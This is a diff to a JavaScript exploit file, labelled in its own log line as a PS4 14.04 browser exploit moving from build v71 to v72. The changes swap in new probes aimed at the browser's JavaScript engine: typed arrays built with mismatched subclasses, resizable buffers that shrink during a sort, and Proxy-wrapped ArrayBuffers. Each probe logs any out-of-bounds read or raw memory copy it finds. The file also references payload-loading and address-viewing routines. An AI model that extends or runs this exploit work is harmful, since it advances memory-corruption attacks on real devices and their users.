@@ -445,223 +445,201 @@ var arw = {
 
 
 
-    // --- v71: SYNCHRONOUS ONLY, no Worker, no heavy alloc ---
-    // v70: Worker hangs PS4, old v67 tests duplicated. All cleaned up.
+    // --- v72: RC set() same-type fast path + sort + new angles ---
+    // v71: RC+RAB auto-tracks (bounded). BPE override ignored by native code.
+    // Species=U8 gives proper Uint8Array view. All bounded.
+    // NEW: Can Float64Array.set(rc) trigger memcpy fast path? (OOB read!)
 
-    // === Test 1: Proxy length confusion for TypedArray ===
-    logger.info('=== Test 1: Proxy length ===');
+    // === Test 1: F64.set(rc) same-type memcpy? ===
+    logger.info('=== Test 1: F64.set(rc) ===');
     (function() {
       try {
-        var callCount = 0;
-        var evil2 = { 0: 65, 1: 66, 2: 67, 3: 68, 4: 69, 5: 70, 6: 71, 7: 72 };
-        Object.defineProperty(evil2, 'length', {
-          get: function() { callCount++; return (callCount <= 1) ? 8 : 100; }
-        });
-        var result = new Uint8Array(evil2);
-        logger.info('U8(evil): len=' + result.length + ' calls=' + callCount + ' [0]=' + result[0] + ' [7]=' + result[7]);
+        var rc = Reflect.construct(Uint8Array, [100], Float64Array);
+        for (var i = 0; i < 100; i++) rc[i] = i;
+        var target = new Float64Array(100);
+        try {
+          target.set(rc);
+          logger.info('F64.set(rc): OK');
+          logger.info('t[0]=' + target[0] + ' t[1]=' + target[1] + ' t[12]=' + target[12]);
+          var isElemByElem = (target[0] === 0 && target[1] === 1 && target[12] === 12);
+          logger.info('elem-by-elem=' + isElemByElem);
+          if (!isElemByElem) {
+            logger.info('*** POSSIBLE MEMCPY! ***');
+            var dv = new DataView(target.buffer);
+            for (var j = 0; j < 5; j++) {
+              logger.info('t_bytes[' + (j*8) + ']=' + dv.getUint8(j*8).toString(16));
+            }
+          }
+          if (target[13] !== 0 && target[13] !== 13) {
+            logger.info('*** OOB LEAK at t[13]! val=' + target[13]);
+          }
+        } catch(e) { logger.info('F64.set(rc) err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test1 err: ' + e.message.substring(0,60)); }
-
-      try {
-        var cc2 = 0;
-        var evil3 = new Proxy(new Uint8Array(10), {
-          get: function(target, prop) {
-            if (prop === 'length') { cc2++; return (cc2 === 1) ? 10 : 1000; }
-            return target[prop];
-          }
-        });
-        var r2 = Uint8Array.from(evil3);
-        logger.info('U8.from(proxy): len=' + r2.length + ' calls=' + cc2);
-      } catch(e) { logger.info('U8.from err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 2: Proxy as TypedArray.set source ===
-    logger.info('=== Test 2: Proxy set source ===');
+    // === Test 2: rc.set(f64) write direction ===
+    logger.info('=== Test 2: rc.set(f64) ===');
     (function() {
       try {
-        var target = new Uint8Array(10);
-        var sc = 0;
-        var evilSrc = new Proxy(new Uint8Array(5), {
-          get: function(t, prop) {
-            if (prop === 'length') { sc++; return (sc === 1) ? 5 : 100; }
-            return t[prop];
-          }
-        });
-        target.set(evilSrc, 0);
-        logger.info('set(proxy): OK calls=' + sc);
-      } catch(e) { logger.info('set err: ' + e.message.substring(0,60)); }
+        var rc = Reflect.construct(Uint8Array, [16], Float64Array);
+        for (var i = 0; i < 16; i++) rc[i] = 0;
+        var src = new Float64Array([Math.PI, Math.E]);
+        rc.set(src);
+        var dv = new DataView(rc.buffer);
+        var byte0 = dv.getUint8(0);
+        var byte1 = dv.getUint8(1);
+        logger.info('rc.set(F64): [0]=' + rc[0] + ' [1]=' + rc[1] + ' byte0=0x' + byte0.toString(16));
+        logger.info('PI truncated=' + (rc[0] === 3) + ' PI raw=0x' + (0x40 | 0x09).toString(16));
+        if (byte0 !== 3 && byte0 !== 0) {
+          logger.info('*** MEMCPY detected! Raw F64 bytes in U8 buffer ***');
+          for (var j = 0; j < 16; j++) logger.info('byte[' + j + ']=0x' + dv.getUint8(j).toString(16));
+        }
+      } catch(e) { logger.info('test2 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 3: MessageChannel AB transfer ===
-    logger.info('=== Test 3: MessageChannel ===');
+    // === Test 3: TypedArray.sort on RC directly ===
+    logger.info('=== Test 3: RC.sort ===');
     (function() {
       try {
-        var ch = new MessageChannel();
-        var ab = new ArrayBuffer(64);
-        var u8 = new Uint8Array(ab);
-        u8[0] = 0xFF;
-        ch.port1.postMessage(ab, [ab]);
-        logger.info('MC: ab.byteLen=' + ab.byteLength + ' u8.len=' + u8.length + ' u8[0]=' + u8[0]);
-        try {
-          var ab2 = new ArrayBuffer(64);
-          ch.port1.postMessage(ab2, [ab2]);
-          var ch2 = new MessageChannel();
-          try {
-            ch2.port1.postMessage(ab2, [ab2]);
-            logger.info('Double transfer: NO ERROR (bug?)');
-          } catch(e2) { logger.info('Double transfer: ' + e2.message.substring(0,60)); }
-          ch2.port1.close(); ch2.port2.close();
-        } catch(e) { logger.info('dbl err: ' + e.message.substring(0,60)); }
-        ch.port1.close(); ch.port2.close();
-      } catch(e) { logger.info('test3 err: ' + e.message.substring(0,60)); }
+        var rc = Reflect.construct(Uint8Array, [20], Float64Array);
+        for (var i = 0; i < 20; i++) rc[i] = 20 - i;
+        logger.info('pre-sort: [0]=' + rc[0] + ' [19]=' + rc[19]);
+        rc.sort();
+        logger.info('post-sort: [0]=' + rc[0] + ' [19]=' + rc[19]);
+        var sorted = true;
+        for (var i = 1; i < 20; i++) { if (rc[i] < rc[i-1]) sorted = false; }
+        logger.info('sorted=' + sorted);
+      } catch(e) { logger.info('RC.sort err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 4: RC + RAB resize combo ===
-    logger.info('=== Test 4: RC + RAB ===');
+    // === Test 4: Array.prototype.sort.call on RC ===
+    logger.info('=== Test 4: Array.sort.call(rc) ===');
     (function() {
       try {
-        var rab = new ArrayBuffer(100, { maxByteLength: 200 });
-        logger.info('RAB: len=' + rab.byteLength + ' max=' + rab.maxByteLength + ' resizable=' + rab.resizable);
-        if (!rab.resizable) { logger.info('RAB not resizable, skip'); return; }
-
-        var rc = Reflect.construct(Uint8Array, [rab], Float64Array);
-        logger.info('RC+RAB: len=' + rc.length + ' byteLen=' + rc.byteLength + ' BPE=' + rc.BYTES_PER_ELEMENT);
-
-        rab.resize(200);
-        logger.info('resize(200): len=' + rc.length + ' byteLen=' + rc.byteLength);
-
+        var rc = Reflect.construct(Uint8Array, [10], Float64Array);
+        for (var i = 0; i < 10; i++) rc[i] = 10 - i;
         try {
-          var s1 = rc.subarray(0, 20);
-          logger.info('sub(0,20): len=' + s1.length + ' byteLen=' + s1.byteLength);
-        } catch(e) { logger.info('sub(0,20) err: ' + e.message.substring(0,60)); }
-
-        rab.resize(50);
-        logger.info('resize(50): len=' + rc.length + ' byteLen=' + rc.byteLength);
-
-        try { logger.info('rc[60]=' + rc[60]); } catch(e) { logger.info('rc[60] err: ' + e.message.substring(0,60)); }
-
-        try {
-          var s2 = rc.subarray(0, 6);
-          logger.info('sub(0,6): len=' + s2.length + ' byteLen=' + s2.byteLength);
-        } catch(e) { logger.info('sub(0,6) err: ' + e.message.substring(0,60)); }
-
-        try {
-          var s3 = rc.subarray(0, 7);
-          logger.info('sub(0,7): len=' + s3.length + ' byteLen=' + s3.byteLength + ' *** OOB! ***');
-        } catch(e) { logger.info('sub(0,7) err: ' + e.message.substring(0,60)); }
+          Array.prototype.sort.call(rc);
+          logger.info('Array.sort: [0]=' + rc[0] + ' [9]=' + rc[9]);
+        } catch(e) { logger.info('Array.sort err: ' + e.message.substring(0,60)); }
       } catch(e) { logger.info('test4 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 5: RC + defineProperty BPE override ===
-    logger.info('=== Test 5: RC BPE override ===');
+    // === Test 5: Proxy as ArrayBuffer for TA constructor ===
+    logger.info('=== Test 5: Proxy AB ===');
     (function() {
       try {
-        var r = Reflect.construct(Uint8Array, [100], Float64Array);
-        logger.info('RC: BPE=' + r.BYTES_PER_ELEMENT);
+        var realAB = new ArrayBuffer(100);
+        var proxyAB = new Proxy(realAB, {
+          get: function(t, p) {
+            if (p === 'byteLength') return 1000;
+            return t[p];
+          }
+        });
         try {
-          Object.defineProperty(r, 'BYTES_PER_ELEMENT', { value: 1 });
-          logger.info('override BPE=1: ' + r.BYTES_PER_ELEMENT);
-          try {
-            var sub = r.subarray(0, 100);
-            logger.info('sub(0,100) BPE=1: len=' + sub.length + ' byteLen=' + sub.byteLength);
-            if (sub.byteLength > 100) logger.info('*** OOB via BPE override! ***');
-          } catch(e) { logger.info('sub BPE=1 err: ' + e.message.substring(0,80)); }
-        } catch(e) { logger.info('defProp err: ' + e.message.substring(0,80)); }
-
-        try {
-          r.constructor = {};
-          r.constructor[Symbol.species] = Uint8Array;
-          var sub2 = r.subarray(0, 100);
-          logger.info('sub species=U8: type=' + sub2.constructor.name + ' len=' + sub2.length + ' byteLen=' + sub2.byteLength);
-        } catch(e) { logger.info('species err: ' + e.message.substring(0,80)); }
+          var ta = new Uint8Array(proxyAB);
+          logger.info('U8(proxyAB): len=' + ta.length + ' byteLen=' + ta.byteLength);
+          if (ta.length > 100) logger.info('*** OOB via proxy AB! ***');
+        } catch(e) { logger.info('U8(proxyAB) err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test5 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 6: RC subarray chaining ===
-    logger.info('=== Test 6: RC sub chain ===');
+    // === Test 6: structuredClone transfer RC ===
+    logger.info('=== Test 6: SC transfer RC ===');
     (function() {
       try {
-        var r = Reflect.construct(Uint8Array, [800], Float64Array);
-        for (var i = 0; i < 800; i++) r[i] = i & 0xFF;
-        var sub1 = r.subarray(0, 100);
-        logger.info('sub1: type=' + sub1.constructor.name + ' len=' + sub1.length + ' byteLen=' + sub1.byteLength);
-        var sub2 = sub1.subarray(0, 10);
-        logger.info('sub2: type=' + sub2.constructor.name + ' len=' + sub2.length + ' byteLen=' + sub2.byteLength + ' BPE=' + sub2.BYTES_PER_ELEMENT);
-        logger.info('sub2[0]=' + sub2[0] + ' sub2[9]=' + sub2[9]);
+        var rc = Reflect.construct(Uint8Array, [100], Float64Array);
+        for (var i = 0; i < 100; i++) rc[i] = i;
+        try {
+          var cloned = structuredClone(rc, { transfer: [rc.buffer] });
+          logger.info('SC transfer: type=' + cloned.constructor.name + ' len=' + cloned.length + ' byteLen=' + cloned.byteLength);
+          logger.info('RC post: len=' + rc.length + ' byteLen=' + rc.byteLength);
+          logger.info('cloned[0]=' + cloned[0] + ' cloned[99]=' + cloned[99]);
+        } catch(e) { logger.info('SC transfer err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test6 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 7: WeakRef + FinalizationRegistry ===
-    logger.info('=== Test 7: WeakRef ===');
+    // === Test 7: RC sort with comparator that resizes ===
+    logger.info('=== Test 7: RC sort+resize ===');
     (function() {
       try {
-        var fired = 0;
-        var fr = new FinalizationRegistry(function(v) { fired++; logger.info('FR: ' + v); });
-        for (var i = 0; i < 5; i++) fr.register({ x: i }, 'obj' + i);
-        logger.info('FR registered 5, fired=' + fired);
-      } catch(e) { logger.info('WeakRef err: ' + e.message.substring(0,60)); }
+        var rab = new ArrayBuffer(100, { maxByteLength: 200 });
+        if (!rab.resizable) { logger.info('RAB not resizable'); return; }
+        var rc = Reflect.construct(Uint8Array, [rab], Float64Array);
+        for (var i = 0; i < 100; i++) rc[i] = 100 - i;
+        var comparisons = 0;
+        try {
+          rc.sort(function(a, b) {
+            comparisons++;
+            if (comparisons === 5) {
+              try { rab.resize(50); } catch(e) {}
+            }
+            return a - b;
+          });
+          logger.info('RC sort+resize: [0]=' + rc[0] + ' comparisons=' + comparisons);
+          logger.info('RAB after: byteLen=' + rab.byteLength + ' rc.len=' + rc.length);
+        } catch(e) { logger.info('sort+resize err: ' + e.message.substring(0,80)); }
+      } catch(e) { logger.info('test7 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 8: eval/Function global access ===
-    logger.info('=== Test 8: eval/Function ===');
+    // === Test 8: Object.getOwnPropertyDescriptors on RC ===
+    logger.info('=== Test 8: RC descriptors ===');
     (function() {
       try {
-        logger.info('eval: ' + eval('1+2'));
-        var fn = new Function('return this');
-        var g = fn();
-        logger.info('Function this: ' + (g === window ? 'window' : typeof g));
+        var rc = Reflect.construct(Uint8Array, [10], Float64Array);
+        var keys = Object.keys(rc);
+        logger.info('RC keys: ' + keys.join(','));
+        var desc0 = Object.getOwnPropertyDescriptor(rc, '0');
+        logger.info('desc[0]: ' + JSON.stringify(desc0));
+        try {
+          Object.defineProperty(rc, '20', { value: 0xCC, writable: true });
+          logger.info('defProp rc[20]: val=' + rc[20]);
+        } catch(e) { logger.info('defProp rc[20] err: ' + e.message.substring(0,60)); }
       } catch(e) { logger.info('test8 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 9: contentEditable ===
-    logger.info('=== Test 9: contentEditable ===');
+    // === Test 9: RC with Atomics ===
+    logger.info('=== Test 9: Atomics on RC ===');
     (function() {
       try {
-        var d = document.createElement('div');
-        d.contentEditable = 'true';
-        document.body.appendChild(d);
-        d.innerHTML = '<b>test</b>';
-        var sel = window.getSelection();
-        var rng = document.createRange();
-        rng.selectNodeContents(d);
-        sel.removeAllRanges();
-        sel.addRange(rng);
-        logger.info('CE: editable=' + d.isContentEditable);
-        var r = document.execCommand('insertHTML', false, '<img src=x>');
-        logger.info('execCommand: ' + r + ' html=' + d.innerHTML.substring(0, 60));
-        document.body.removeChild(d);
+        var rc = Reflect.construct(Uint8Array, [100], Int32Array);
+        logger.info('RC U8->I32: len=' + rc.length + ' BPE=' + rc.BYTES_PER_ELEMENT);
+        for (var i = 0; i < 100; i++) rc[i] = 0;
+        try {
+          var old = Atomics.exchange(rc, 0, 42);
+          logger.info('Atomics.exchange: old=' + old + ' rc[0]=' + rc[0]);
+        } catch(e) { logger.info('Atomics err: ' + e.message.substring(0,80)); }
+        try {
+          Atomics.store(rc, 10, 99);
+          logger.info('Atomics.store: rc[10]=' + rc[10]);
+        } catch(e) { logger.info('Atomics.store err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test9 err: ' + e.message.substring(0,60)); }
     })();
 
-    // === Test 10: RegExp exploitation ===
-    logger.info('=== Test 10: RegExp ===');
+    // === Test 10: JSON.parse reviver with TA ===
+    logger.info('=== Test 10: JSON reviver ===');
     (function() {
       try {
-        var execCount = 0;
-        var evilRe = /x/;
-        evilRe.exec = function(s) {
-          execCount++;
-          if (execCount > 5) return null;
-          return { 0: 'x', index: 0, length: 1 };
-        };
+        var reviveCount = 0;
+        var ta = new Uint8Array(10);
+        var json = '{"0":65,"1":66,"2":67,"length":10}';
+        var parsed = JSON.parse(json, function(key, val) {
+          reviveCount++;
+          if (key === 'length') return 1000;
+          return val;
+        });
+        logger.info('JSON reviver: len=' + parsed.length + ' calls=' + reviveCount);
         try {
-          var r = 'xxxxxx'.replace(evilRe, function() { return 'y'; });
-          logger.info('replace(evilRe): ' + r + ' execs=' + execCount);
-        } catch(e) { logger.info('replace err: ' + e.message.substring(0,60)); }
-
-        var splitCount = 0;
-        var evilSplit = { [Symbol.split]: function(s) {
-          splitCount++;
-          return ['a', 'b', 'c'];
-        }};
-        var r2 = 'hello'.split(evilSplit);
-        logger.info('split(evil): ' + r2.join(',') + ' calls=' + splitCount);
+          var ta2 = new Uint8Array(parsed);
+          logger.info('U8(parsed): len=' + ta2.length + ' [0]=' + ta2[0]);
+        } catch(e) { logger.info('U8(parsed) err: ' + e.message.substring(0,60)); }
       } catch(e) { logger.info('test10 err: ' + e.message.substring(0,60)); }
     })();
 
     // Allow async tests to complete
     setTimeout(function() {
       logger.info('=== async tests done ===');
-      throw new Error('v71 sync-only probe complete');
+      throw new Error('v72 set-memcpy+sort+resize probe complete');
     }, 3000);
   },
   view: function(addr) {
@@ -1683,7 +1661,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v71 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v72 ===');
 
   try {
     version.init();
